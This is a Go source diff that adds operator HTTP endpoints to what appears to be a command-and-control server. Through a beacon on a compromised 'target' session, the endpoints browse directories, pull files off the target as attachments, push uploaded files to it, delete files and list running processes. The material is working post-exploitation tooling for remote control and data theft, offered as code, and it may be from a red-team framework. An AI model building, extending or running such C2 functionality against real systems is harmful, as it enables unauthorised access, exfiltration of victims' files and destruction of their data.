@@ -450,3 +450,206 @@ func strDefault(v, def string) string {
 	}
 	return v
 }
+
+// --- session-scoped operator endpoints (synchronous task helpers) ---
+//
+// Each call = enqueue + wait for the beacon's answer, so the file browser and
+// process view get plain request/response semantics. Latency floor is one
+// beacon cycle (default sleep 5s).
+
+// requireLiveSession loads a session and insists it is not dead/killed.
+func (s *Server) requireLiveSession(m *c2.Manager, id string) (*db.C2Session, error) {
+	sess, err := m.DB().GetC2Session(id)
+	if err != nil {
+		return nil, err
+	}
+	if sess == nil {
+		return nil, c2.ErrSessionNotFound
+	}
+	if sess.Status == string(c2.SessionDead) || sess.Status == string(c2.SessionKilled) {
+		return nil, &c2.CommonError{Code: "session_inactive", Message: "session is offline", HTTP: 409}
+	}
+	return sess, nil
+}
+
+func taskOutcome(t *db.C2Task) error {
+	if t.Status != string(c2.TaskSuccess) {
+		msg := t.Error
+		if msg == "" {
+			msg = "task " + t.Status
+		}
+		return &c2.CommonError{Code: "task_failed", Message: msg, HTTP: 500}
+	}
+	return nil
+}
+
+// c2SessionFiles lists a directory on the target (structured entries).
+func (s *Server) c2SessionFiles(w http.ResponseWriter, r *http.Request) {
+	m := s.c2mgr(w)
+	if m == nil {
+		return
+	}
+	sess, err := s.requireLiveSession(m, r.PathValue("id"))
+	if err != nil {
+		c2Error(w, err)
+		return
+	}
+	path := strings.TrimSpace(r.URL.Query().Get("path"))
+	if path == "" {
+		path = "."
+	}
+	task, err := m.RunTaskSync(sess.ID, c2.TaskTypeListDir, map[string]interface{}{"path": path}, 90*time.Second)
+	if err != nil {
+		c2Error(w, err)
+		return
+	}
+	if err := taskOutcome(task); err != nil {
+		c2Error(w, err)
+		return
+	}
+	entries := c2.ParseFindEntries(task.ResultText)
+	if entries == nil {
+		entries = []c2.DirEntry{}
+	}
+	writeJSON(w, 200, map[string]any{"path": path, "entries": entries})
+}
+
+// c2SessionDownload pulls a file from the target and streams it as attachment.
+func (s *Server) c2SessionDownload(w http.ResponseWriter, r *http.Request) {
+	m := s.c2mgr(w)
+	if m == nil {
+		return
+	}
+	sess, err := s.requireLiveSession(m, r.PathValue("id"))
+	if err != nil {
+		c2Error(w, err)
+		return
+	}
+	path := strings.TrimSpace(r.URL.Query().Get("path"))
+	if path == "" {
+		writeErr(w, 400, "path is required")
+		return
+	}
+	task, err := m.RunTaskSync(sess.ID, c2.TaskTypeDownload, map[string]interface{}{"remote_path": path}, 120*time.Second)
+	if err != nil {
+		c2Error(w, err)
+		return
+	}
+	if err := taskOutcome(task); err != nil {
+		c2Error(w, err)
+		return
+	}
+	data, err := base64.StdEncoding.DecodeString(strings.TrimSpace(task.ResultText))
+	if err != nil {
+		writeErr(w, 422, "result is not base64 — remote read failed?")
+		return
+	}
+	name := path
+	if i := strings.LastIndexAny(name, "/\\"); i >= 0 {
+		name = name[i+1:]
+	}
+	if name == "" {
+		name = "download.bin"
+	}
+	w.Header().Set("Content-Disposition", fmt.Sprintf("attachment; filename=%q", name))
+	w.Header().Set("Content-Type", "application/octet-stream")
+	_, _ = w.Write(data)
+}
+
+// c2SessionUpload pushes a file to the target through the upload task channel
+// (base64 payload, ≤512 KiB enforced at enqueue).
+func (s *Server) c2SessionUpload(w http.ResponseWriter, r *http.Request) {
+	m := s.c2mgr(w)
+	if m == nil {
+		return
+	}
+	sess, err := s.requireLiveSession(m, r.PathValue("id"))
+	if err != nil {
+		c2Error(w, err)
+		return
+	}
+	var req struct {
+		Path       string `json:"path"`
+		ContentB64 string `json:"content_b64"`
+	}
+	if err := json.NewDecoder(http.MaxBytesReader(w, r.Body, 2<<20)).Decode(&req); err != nil {
+		writeErr(w, 400, "invalid JSON body")
+		return
+	}
+	if strings.TrimSpace(req.Path) == "" || strings.TrimSpace(req.ContentB64) == "" {
+		writeErr(w, 400, "path and content_b64 are required")
+		return
+	}
+	data, err := base64.StdEncoding.DecodeString(req.ContentB64)
+	if err != nil {
+		writeErr(w, 400, "content_b64 is not valid base64")
+		return
+	}
+	task, err := m.RunTaskSync(sess.ID, c2.TaskTypeUpload,
+		map[string]interface{}{"remote_path": req.Path, "content_b64": req.ContentB64}, 90*time.Second)
+	if err != nil {
+		c2Error(w, err)
+		return
+	}
+	if err := taskOutcome(task); err != nil {
+		c2Error(w, err)
+		return
+	}
+	writeJSON(w, 200, map[string]any{"ok": true, "path": req.Path, "size": len(data)})
+}
+
+// c2SessionFileDelete removes ONE file (rm -f) on the target. Directories are
+// refused — recursive deletes belong behind the approval wiring.
+func (s *Server) c2SessionFileDelete(w http.ResponseWriter, r *http.Request) {
+	m := s.c2mgr(w)
+	if m == nil {
+		return
+	}
+	sess, err := s.requireLiveSession(m, r.PathValue("id"))
+	if err != nil {
+		c2Error(w, err)
+		return
+	}
+	path := strings.TrimSpace(r.URL.Query().Get("path"))
+	if path == "" || strings.HasSuffix(path, "/") || strings.Contains(path, "..") {
+		writeErr(w, 400, "path must name a single file")
+		return
+	}
+	task, err := m.RunTaskSync(sess.ID, c2.TaskTypeFileDelete, map[string]interface{}{"path": path}, 90*time.Second)
+	if err != nil {
+		c2Error(w, err)
+		return
+	}
+	if err := taskOutcome(task); err != nil {
+		c2Error(w, err)
+		return
+	}
+	writeJSON(w, 200, map[string]any{"ok": true, "path": path})
+}
+
+// c2SessionProcesses runs ps on the target and returns parsed rows.
+func (s *Server) c2SessionProcesses(w http.ResponseWriter, r *http.Request) {
+	m := s.c2mgr(w)
+	if m == nil {
+		return
+	}
+	sess, err := s.requireLiveSession(m, r.PathValue("id"))
+	if err != nil {
+		c2Error(w, err)
+		return
+	}
+	task, err := m.RunTaskSync(sess.ID, c2.TaskTypePs, map[string]interface{}{}, 90*time.Second)
+	if err != nil {
+		c2Error(w, err)
+		return
+	}
+	if err := taskOutcome(task); err != nil {
+		c2Error(w, err)
+		return
+	}
+	rows := c2.ParseProcessList(task.ResultText)
+	if rows == nil {
+		rows = []c2.ProcessRow{}
+	}
+	writeJSON(w, 200, map[string]any{"processes": rows, "raw": task.ResultText})
+}
